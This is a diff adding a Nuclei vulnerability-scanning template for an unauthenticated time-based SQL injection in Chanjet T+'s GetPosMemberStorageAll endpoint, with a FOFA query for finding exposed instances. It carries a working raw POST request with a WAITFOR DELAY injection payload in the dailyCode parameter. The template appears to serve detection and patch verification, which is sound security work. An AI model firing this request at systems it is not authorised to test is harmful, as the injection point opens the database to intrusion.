@@ -1,0 +1,50 @@
+id: changjet-tplus-possyncservice-getposmemberstorageall-sqli
+
+info:
+  name: 畅捷通T+ POSSyncService GetPosMemberStorageAll time-based SQL injection
+  author: Tjpan
+  severity: high
+  description: |
+    畅捷通T+ /tplus/POSSyncService.asmx/GetPosMemberStorageAll 接口的 dailyCode 参数存在 SQL 注入。
+    该接口无需认证即可访问，dailyCode 被拼接进 SQL 语句执行，注入 waitfor delay 可触发 MSSQL
+    延时等待，属时间盲注（无需登录即可利用）。
+    本模板以 5 秒延时为验证载荷，需同时满足响应码 200 且耗时落在 5~12 秒区间才判定存在注入——
+    上界用于排除"服务器本身响应就慢"的误报，状态码 200 用于排除"500 报错页耗时也超 5 秒"的误报。
+    影响版本: T+2026 补丁号<2026.000.000.00157；T+13.0 补丁号<13.000.001.0573。FOFA: app="畅捷通-TPlus"
+  classification:
+    cwe-id: CWE-89
+  tags: changjet,tplus,sqli,time-based,mssql,waitfor,possyncservice
+
+  metadata:
+    fofa-query: app="畅捷通-TPlus"
+
+http:
+  - raw:
+      # 时间盲注：dailyCode 注入 waitfor delay '0:0:5'
+      # 注释只能写在 raw 字面量块外面：块内每一行都是请求原文，写 # 会被当成非法请求头
+      - |
+        @timeout: 30s
+        POST /tplus/POSSyncService.asmx/GetPosMemberStorageAll HTTP/1.1
+        Host: {{Hostname}}
+        Accept-Encoding: gzip
+        Connection: keep-alive
+        Content-Type: application/x-www-form-urlencoded
+        User-Agent: Mozilla/5.0 (Macintosh; Intel Mac OS X 14_3_1) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.3.1 Safari/605.1.15
+
+        accNum=1&poscode=1&shiftCode=1&dailyCode=1';WAITFOR DELAY '0:0:5'--
+
+    matchers-condition: and
+    matchers:
+      # 状态码必须为 200：目标返回 500 报错时耗时同样可能超过 5 秒，
+      # 只卡耗时会把报错页面误判成延时注入，故必须同时限定 200。
+      - type: status
+        status:
+          - 200
+      # 下界 5s：对应注入的 WAITFOR DELAY '0:0:5'
+      - type: dsl
+        dsl:
+          - "duration >= 5"
+      # 上界 12s：排除服务器本身慢导致的误报（不能写成 5 <= duration <= 12，nuclei DSL 不支持链式比较）
+      - type: dsl
+        dsl:
+          - "duration <= 12"
